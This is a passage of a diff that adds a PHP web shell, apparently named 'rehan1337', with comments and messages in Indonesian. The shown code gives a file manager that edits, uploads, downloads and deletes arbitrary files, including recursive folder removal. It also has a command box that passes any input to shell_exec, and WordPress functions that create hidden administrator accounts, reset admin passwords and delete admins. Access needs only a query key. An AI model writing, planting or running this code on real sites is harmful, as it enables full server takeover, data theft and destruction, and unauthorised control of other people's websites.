+        $html .= "<td class='mono dim'>" . htmlspecialchars($u->user_registered) . "</td>";
+        $html .= "<td>" . $role_badge . "</td>";
+        $html .= "<td class='actions'>" . $reset_btn . $del_btn . "</td>";
+        $html .= "</tr>";
+    }
+    $html .= "</tbody></table>";
+    $html .= "<div class='modal-note'>💡 <b>RESET</b> = ganti password admin. <b>DEL</b> = hapus admin permanen. Admin terakhir &amp; diri sendiri tidak bisa dihapus.</div>";
+    return $html;
+}
+
+// ---- LIST DIRECTORY ----
+function list_directory($path) {
+    $items = @scandir($path);
+    if ($items === false) {
+        return "<div class='toast error'>Tidak bisa membaca folder: " . htmlspecialchars($path) . "</div>";
+    }
+    $out = "<table class='file-table'>\n";
+    $out .= "<thead><tr><th>TYPE</th><th>NAME</th><th>SIZE</th><th>PERMS</th><th>MODIFIED</th><th>ACTIONS</th></tr></thead><tbody>\n";
+    foreach ($items as $item) {
+        if ($item == '.' || $item == '..') continue;
+        $full = $path . DIRECTORY_SEPARATOR . $item;
+        $is_dir = is_dir($full);
+        $size = $is_dir ? 'DIR' : human_size(@filesize($full) ?: 0);
+        $perms = substr(sprintf('%o', @fileperms($full)), -4);
+        $mtime = date('Y-m-d H:i', @filemtime($full) ?: time());
+        $name = htmlspecialchars($item);
+        $type = $is_dir ? 'DIR' : file_type_label($item);
+        $cls  = $is_dir ? 'row-dir' : 'row-file';
+
+        if ($is_dir) {
+            $link = "<a class='fname dir' href='?" . http_build_query(['rehan1337'=>'', 'path'=>$full]) . "'>" . $name . "/</a>";
+        } else {
+            $link = "<span class='fname file'>" . $name . "</span>";
+        }
+
+        $actions = "";
+        if (!$is_dir) {
+            $actions .= "<a class='btn btn-edit' href='?" . http_build_query(['rehan1337'=>'', 'path'=>$path, 'edit'=>$full]) . "'>EDIT</a>";
+            $actions .= "<a class='btn btn-rename' href='?" . http_build_query(['rehan1337'=>'', 'path'=>$path, 'rename'=>$full]) . "'>RENAME</a>";
+            $actions .= "<a class='btn btn-dl' href='?" . http_build_query(['rehan1337'=>'', 'path'=>$path, 'dl'=>$full]) . "'>GET</a>";
+            $actions .= "<a class='btn btn-del' href='?" . http_build_query(['rehan1337'=>'', 'path'=>$path, 'del'=>$full]) . "' onclick='return confirm(\"Hapus file ini?\")'>DEL</a>";
+        } else {
+            $actions .= "<a class='btn btn-rename' href='?" . http_build_query(['rehan1337'=>'', 'path'=>$path, 'rename'=>$full]) . "'>RENAME</a>";
+            $actions .= "<a class='btn btn-rm' href='?" . http_build_query(['rehan1337'=>'', 'path'=>$path, 'rmdir'=>$full]) . "' onclick='return confirm(\"rm -rf folder ini beserta isinya?\")'>RM -RF</a>";
+        }
+
+        $out .= "<tr class='$cls'>";
+        $out .= "<td class='type-cell'><span class='badge badge-" . strtolower($type) . "'>$type</span></td>";
+        $out .= "<td>$link</td>";
+        $out .= "<td class='mono'>$size</td>";
+        $out .= "<td class='mono'>$perms</td>";
+        $out .= "<td class='mono dim'>$mtime</td>";
+        $out .= "<td class='actions'>$actions</td>";
+        $out .= "</tr>\n";
+    }
+    $out .= "</tbody></table>\n";
+    return $out;
+}
+
+// ---- EDIT FILE ----
+function edit_file($file) {
+    if ($_SERVER['REQUEST_METHOD'] == 'POST' && isset($_POST['save'])) {
+        file_put_contents($file, $_POST['content']);
+        echo "<div class='toast success'>File tersimpan: " . htmlspecialchars($file) . "</div>";
+    }
+    $content = file_exists($file) ? htmlspecialchars(file_get_contents($file)) : '';
+    $out  = "<div class='editor-head'>";
+    $out .= "<span class='dot red'></span><span class='dot yellow'></span><span class='dot green'></span>";
+    $out .= "<span class='editor-title'>" . htmlspecialchars($file) . "</span>";
+    $out .= "</div>";
+    $out .= "<form method='POST' class='editor-form'>";
+    $out .= "<textarea name='content' class='editor' spellcheck='false'>$content</textarea>";
+    $out .= "<input type='hidden' name='rehan1337' value=''>";
+    $out .= "<input type='hidden' name='path' value='" . htmlspecialchars(dirname($file)) . "'>";
+    $out .= "<div class='editor-actions'><input type='submit' name='save' value='SAVE FILE' class='btn-lg btn-save'></div>";
+    $out .= "</form>";
+    return $out;
+}
+
+// ---- RENAME UI ----
+function rename_ui($file) {
+    $base = basename($file);
+    $dir = dirname($file);
+    $out  = "<div class='editor-head'>";
+    $out .= "<span class='dot red'></span><span class='dot yellow'></span><span class='dot green'></span>";
+    $out .= "<span class='editor-title'>RENAME // " . htmlspecialchars($file) . "</span>";
+    $out .= "</div>";
+    $out .= "<form method='POST' class='rename-form'>";
+    $out .= "<div class='rename-body'>";
+    $out .= "<label class='rename-label'>Nama baru</label>";
+    $out .= "<input type='text' name='newname' class='rename-input' value='" . htmlspecialchars($base) . "' autocomplete='off'>";
+    $out .= "</div>";
+    $out .= "<input type='hidden' name='renametarget' value='" . htmlspecialchars($file) . "'>";
+    $out .= "<input type='hidden' name='rehan1337' value=''>";
+    $out .= "<input type='hidden' name='path' value='" . htmlspecialchars($dir) . "'>";
+    $out .= "<div class='editor-actions'><input type='submit' name='dorename' value='RENAME' class='btn-lg btn-save'></div>";
+    $out .= "</form>";
+    return $out;
+}
+
+// ---- HANDLE ACTIONS ----
+$action_output = '';
+$modal_html = '';
+$auto_open_modal = false;
+$flash_message = '';
+
+if (isset($_GET['del'])) {
+    $t = $_GET['del'];
+    if (file_exists($t) && is_file($t)) {
+        unlink($t);
+        $action_output = "<div class='toast success'>File dihapus: " . htmlspecialchars($t) . "</div>";
+    }
+}
+if (isset($_GET['rmdir'])) {
+    $t = $_GET['rmdir'];
+    if (is_dir($t)) {
+        rrmdir($t);
+        $action_output = "<div class='toast success'>Folder dihapus (rm -rf): " . htmlspecialchars($t) . "</div>";
+    }
+}
+if (isset($_GET['dl'])) {
+    $t = $_GET['dl'];
+    if (file_exists($t) && is_file($t)) {
+        header('Content-Type: application/octet-stream');
+        header('Content-Disposition: attachment; filename="' . basename($t) . '"');
+        header('Content-Length: ' . filesize($t));
+        readfile($t);
+        exit;
+    }
+}
+
+// Rename handler
+if (isset($_POST['dorename']) && isset($_POST['renametarget']) && isset($_POST['newname'])) {
+    $target = $_POST['renametarget'];
+    $newname = trim($_POST['newname']);
+    if ($newname !== '' && file_exists($target)) {
+        $newpath = dirname($target) . DIRECTORY_SEPARATOR . $newname;
+        if (rename($target, $newpath)) {
+            $action_output = "<div class='toast success'>Renamed: " . htmlspecialchars(basename($target)) . " -> " . htmlspecialchars($newname) . "</div>";
+        } else {
+            $action_output = "<div class='toast error'>Gagal rename.</div>";
+        }
+    }
+}
+
+// Rename UI
+if (isset($_GET['rename'])) {
+    $rf = $_GET['rename'];
+    if (file_exists($rf)) {
+        echo "<!DOCTYPE html><html><head><title>RENAME // " . htmlspecialchars(basename($rf)) . "</title>";
+        echo "<style>";
+        echo "body{background:#08080c;color:#c8c8d0;font-family:'Courier New',monospace;padding:24px;margin:0;}";
+        echo "a{color:#00f0ff;text-decoration:none;}a:hover{text-shadow:0 0 8px #00f0ff;}";
+        echo ".editor-head{background:#12121a;padding:10px 14px;border:1px solid #1f1f2e;border-bottom:none;display:flex;align-items:center;gap:8px;border-radius:6px 6px 0 0;}";
+        echo ".dot{width:12px;height:12px;border-radius:50%;display:inline-block;}";
+        echo ".dot.red{background:#ff5f56;}.dot.yellow{background:#ffbd2e;}.dot.green{background:#27c93f;}";
+        echo ".editor-title{margin-left:14px;color:#7a7a9a;font-size:13px;}";
+        echo ".rename-form{margin:0;}";
+        echo ".rename-body{background:#0d0d14;border:1px solid #1f1f2e;border-top:none;padding:30px;display:flex;flex-direction:column;gap:12px;}";
+        echo ".rename-label{color:#5a5a7a;font-size:11px;letter-spacing:3px;}";
+        echo ".rename-input{background:#05050a;border:1px solid #1f1f2e;color:#00ff9c;padding:14px 16px;font-family:'Courier New',monospace;font-size:16px;outline:none;border-radius:4px;transition:0.2s;}";
+        echo ".rename-input:focus{border-color:#00f0ff;box-shadow:0 0 20px -4px #00f0ff;color:#fff;}";
+        echo ".editor-actions{padding:18px 0;}";
+        echo ".btn-lg{padding:12px 28px;font-family:'Courier New',monospace;font-size:14px;letter-spacing:2px;cursor:pointer;border-radius:4px;border:1px solid;background:transparent;color:#00ff9c;border-color:#00ff9c;transition:0.2s;}";
+        echo ".btn-lg:hover{background:#00ff9c;color:#000;box-shadow:0 0 20px #00ff9c;}";
+        echo "</style></head><body>";
+        echo "<a href='?" . http_build_query(['rehan1337'=>'', 'path'=>dirname($rf)]) . "'>&lt; BACK TO LIST</a><br><br>";
+        echo rename_ui($rf);
+        echo "</body></html>";
+        exit;
+    }
+}
+
+// Editor UI
+if (isset($_GET['edit'])) {
+    $ef = $_GET['edit'];
+    if (file_exists($ef) && is_file($ef)) {
+        echo "<!DOCTYPE html><html><head><title>EDIT // " . htmlspecialchars(basename($ef)) . "</title>";
+        echo "<style>";
+        echo "body{background:#08080c;color:#c8c8d0;font-family:'Courier New',monospace;padding:24px;margin:0;}";
+        echo "a{color:#00f0ff;text-decoration:none;}a:hover{text-shadow:0 0 8px #00f0ff;}";
+        echo ".editor-head{background:#12121a;padding:10px 14px;border:1px solid #1f1f2e;border-bottom:none;display:flex;align-items:center;gap:8px;border-radius:6px 6px 0 0;}";
+        echo ".dot{width:12px;height:12px;border-radius:50%;display:inline-block;}";
+        echo ".dot.red{background:#ff5f56;}.dot.yellow{background:#ffbd2e;}.dot.green{background:#27c93f;}";
+        echo ".editor-title{margin-left:14px;color:#7a7a9a;font-size:13px;}";
+        echo ".editor-form{margin:0;}";
+        echo ".editor{width:100%;box-sizing:border-box;min-height:65vh;background:#0d0d14;color:#00ff9c;border:1px solid #1f1f2e;border-top:none;padding:18px;font-family:'Courier New',monospace;font-size:14px;line-height:1.6;outline:none;resize:vertical;}";
+        echo ".editor:focus{box-shadow:0 0 0 1px #00f0ff inset;}";
+        echo ".editor-actions{padding:14px 0;}";
+        echo ".btn-lg{padding:12px 28px;font-family:'Courier New',monospace;font-size:14px;letter-spacing:2px;cursor:pointer;border-radius:4px;border:1px solid;background:transparent;color:#00ff9c;border-color:#00ff9c;transition:0.2s;}";
+        echo ".btn-lg:hover{background:#00ff9c;color:#000;box-shadow:0 0 20px #00ff9c;}";
+        echo "</style></head><body>";
+        echo "<a href='?" . http_build_query(['rehan1337'=>'', 'path'=>dirname($ef)]) . "'>&lt; BACK TO LIST</a><br><br>";
+        echo edit_file($ef);
+        echo "</body></html>";
+        exit;
+    }
+}
+
+if ($_SERVER['REQUEST_METHOD'] == 'POST' && isset($_FILES['uploaded'])) {
+    $target_file = $base_path . DIRECTORY_SEPARATOR . basename($_FILES['uploaded']['name']);
+    if (move_uploaded_file($_FILES['uploaded']['tmp_name'], $target_file)) {
+        $action_output = "<div class='toast success'>Upload sukses: " . htmlspecialchars(basename($_FILES['uploaded']['name'])) . "</div>";
+    } else {
+        $action_output = "<div class='toast error'>Upload gagal.</div>";
+    }
+}
+
+if (isset($_POST['cmd']) && $_POST['cmd'] !== '') {
+    $cmd = $_POST['cmd'];
+    $output = shell_exec($cmd . ' 2>&1');
+    $action_output .= "<div class='term'><div class='term-head'><span class='prompt'>root@rehan1337</span>:<span class='path'>~</span>$ " . htmlspecialchars($cmd) . "</div><pre class='term-body'>" . htmlspecialchars($output) . "</pre></div>";
+}
+
+if (isset($_POST['newfile']) && $_POST['newfile'] !== '') {
+    $nf = $base_path . DIRECTORY_SEPARATOR . $_POST['newfile'];
+    file_put_contents($nf, '');
+    $action_output .= "<div class='toast success'>File dibuat: " . htmlspecialchars($_POST['newfile']) . "</div>";
+}
+
+if (isset($_POST['newdir']) && $_POST['newdir'] !== '') {
+    $nd = $base_path . DIRECTORY_SEPARATOR . $_POST['newdir'];
+    mkdir($nd, 0755);
+    $action_output .= "<div class='toast success'>Folder dibuat: " . htmlspecialchars($_POST['newdir']) . "</div>";
+}
+
+// ---- WP CREATE ADMIN ----
+if (isset($_POST['wp_create_admin'])) {
+    $wp_user  = trim($_POST['wp_user']);
+    $wp_pass  = trim($_POST['wp_pass']);
+    $wp_email = trim($_POST['wp_email']);
+
+    $term  = "<div class='term'>";
+    $term .= "<div class='term-head'><span class='prompt'>wp-admin</span>:<span class='path'>~</span>$ wp create-admin --user=" . htmlspecialchars($wp_user) . "</div>";
+    $term .= "<pre class='term-body'>";
+
+    if ($wp_user === '' || $wp_pass === '' || $wp_email === '') {
+        $term .= "❌ Semua field wajib diisi (username, password, email).\n";
+        $term .= "</pre></div>";
+        $action_output .= $term;
+    } else {
+        $wp_load = find_wp_load($base_path);
+        if (!$wp_load) {
+            $term .= "❌ wp-load.php tidak ditemukan.\n";
+            $term .= "    Dicari di: " . htmlspecialchars($base_path) . "\n";
+            $term .= "    Pastikan current path ada di root WordPress.\n";
+            $term .= "</pre></div>";
+            $action_output .= $term;
+        } else {
+            $term .= "📂 Found: " . htmlspecialchars($wp_load) . "\n\n";
+            ob_start();
+            require_once($wp_load);
+            ob_end_clean();
+
+            if (username_exists($wp_user)) {
+                $existing = get_user_by('login', $wp_user);
+                wp_set_password($wp_pass, $existing->ID);
+                $uid = $existing->ID;
+                $term .= "♻️  User '" . htmlspecialchars($wp_user) . "' sudah ada, password direset.\n";
+            } else {
+                $uid = wp_create_user($wp_user, $wp_pass, $wp_email);
+                if (is_wp_error($uid)) {
+                    $term .= "❌ Gagal: " . htmlspecialchars($uid->get_error_message()) . "\n";
+                    $uid = null;
+                } else {
+                    $term .= "✅ User '" . htmlspecialchars($wp_user) . "' berhasil dibuat (ID: $uid).\n";
+                }
+            }
+
+            if ($uid) {
+                $u = new WP_User($uid);
+                $u->set_role('administrator');
+                $term .= "👑 Role: administrator\n";
+                $term .= "🔑 Login: " . htmlspecialchars($wp_user) . " / " . htmlspecialchars($wp_pass) . "\n";
+                $term .= "📧 Email: " . htmlspecialchars($wp_email) . "\n\n";
+                $term .= "⚠️  HAPUS script ini setelah selesai!\n";
+                $action_output = "<div class='toast success'>WP Admin dibuat/reset: " . htmlspecialchars($wp_user) . "</div>" . $term . "</pre></div>";
+                $term = '';
+            }
+            if ($term !== '') {
+                $term .= "</pre></div>";
+                $action_output .= $term;
+            }
+        }
+    }
+}
+
+// ---- WP LIST ADMINS ----
+if (isset($_POST['wp_list_admins'])) {
+    $auto_open_modal = true;
+
+    $wp_load = find_wp_load($base_path);
+    if (!$wp_load) {
+        $modal_html = "<div class='modal-empty'>❌ wp-load.php tidak ditemukan.<br><br>Pastikan current path ada di root WordPress.</div>";
+    } else {
+        ob_start();
+        require_once($wp_load);
+        ob_end_clean();
+        $modal_html = render_admin_table();
+    }
+}
+
+// ---- WP DELETE ADMIN ----
+if (isset($_POST['wp_delete_admin'])) {
+    $del_id   = trim($_POST['del_id'] ?? '');
+    $del_user = trim($_POST['del_user'] ?? '');
+
+    $term  = "<div class='term'>";
+    $term .= "<div class='term-head'><span class='prompt'>wp-admin</span>:<span class='path'>~</span>$ wp user delete "
+           . htmlspecialchars($del_id !== '' ? "id=$del_id" : "login=$del_user") . " --yes</div>";
+    $term .= "<pre class='term-body'>";
+
+    if ($del_id === '' && $del_user === '') {
+        $term .= "❌ Isi salah satu: User ID atau Username.\n";
+    } else {
+        $wp_load = find_wp_load($base_path);
+        if (!$wp_load) {
+            $term .= "❌ wp-load.php tidak ditemukan.\n";
+        } else {
+            ob_start();
+            require_once($wp_load);
+            ob_end_clean();
+
+            if ($del_id !== '') {
+                $target = get_user_by('id', (int)$del_id);
+            } else {
+                $target = get_user_by('login', $del_user);
+            }
+
+            if (!$target) {
+                $term .= "❌ User tidak ditemukan.\n";
+            } elseif (!in_array('administrator', (array)$target->roles, true)) {
+                $term .= "⚠️  User '" . htmlspecialchars($target->user_login) . "' bukan administrator. Dibatalkan.\n";
+            } elseif ((int)$target->ID === (int)get_current_user_id()) {
+                $term .= "⚠️  Tidak bisa hapus diri sendiri (ID: " . $target->ID . ").\n";
+            } elseif (count(get_users(['role' => 'administrator'])) <= 1) {
+                $term .= "⚠️  Ini administrator terakhir. Dibatalkan (biar WP gak lockout).\n";
+            } else {
+                require_once(ABSPATH . 'wp-admin/includes/user.php');
+                $deleted = wp_delete_user($target->ID);
+                if ($deleted) {
+                    $term .= "✅ User '" . htmlspecialchars($target->user_login)
+                          . "' (ID: " . $target->ID . ") berhasil dihapus.\n";
+                    $flash_message = "Admin dihapus: " . htmlspecialchars($target->user_login);
+                } else {
+                    $term .= "❌ Gagal menghapus user.\n";
+                }
+            }
+        }
+    }
+    $term .= "</pre></div>";
+    $action_output .= $term;
+
+    $auto_open_modal = true;
+    $wp_load = find_wp_load($base_path);
+    if ($wp_load) {
+        ob_start();
+        require_once($wp_load);
+        ob_end_clean();
+        $modal_html = render_admin_table();
+    } else {
+        $modal_html = "<div class='modal-empty'>❌ wp-load.php tidak ditemukan.</div>";
+    }
+}
+
+// ---- WP RESET ADMIN PASSWORD ----
+if (isset($_POST['wp_reset_admin'])) {
+    $rs_id   = trim($_POST['reset_id']   ?? '');
+    $rs_user = trim($_POST['reset_user'] ?? '');
+    $rs_pass = trim($_POST['reset_pass'] ?? '');
+
+    $term  = "<div class='term'>";
+    $term .= "<div class='term-head'><span class='prompt'>wp-admin</span>:<span class='path'>~</span>$ wp user update "
+           . htmlspecialchars($rs_id !== '' ? "id=$rs_id" : "login=$rs_user") . " --user_pass=***</div>";
+    $term .= "<pre class='term-body'>";
+
+    if ($rs_pass === '') {
+        $term .= "❌ Password baru wajib diisi.\n";
+    } elseif (strlen($rs_pass) < 6) {
+        $term .= "❌ Password minimal 6 karakter.\n";
+    } else {
+        $wp_load = find_wp_load($base_path);
+        if (!$wp_load) {
+            $term .= "❌ wp-load.php tidak ditemukan.\n";
+        } else {
+            ob_start();
+            require_once($wp_load);
+            ob_end_clean();
+
+            if ($rs_id !== '') {
+                $target = get_user_by('id', (int)$rs_id);
+            } else {
+                $target = get_user_by('login', $rs_user);
+            }
+
+            if (!$target) {
+                $term .= "❌ User tidak ditemukan.\n";
+            } elseif (!in_array('administrator', (array)$target->roles, true)) {
+                $term .= "⚠️  User '" . htmlspecialchars($target->user_login) . "' bukan administrator. Dibatalkan.\n";
+            } else {
+                wp_set
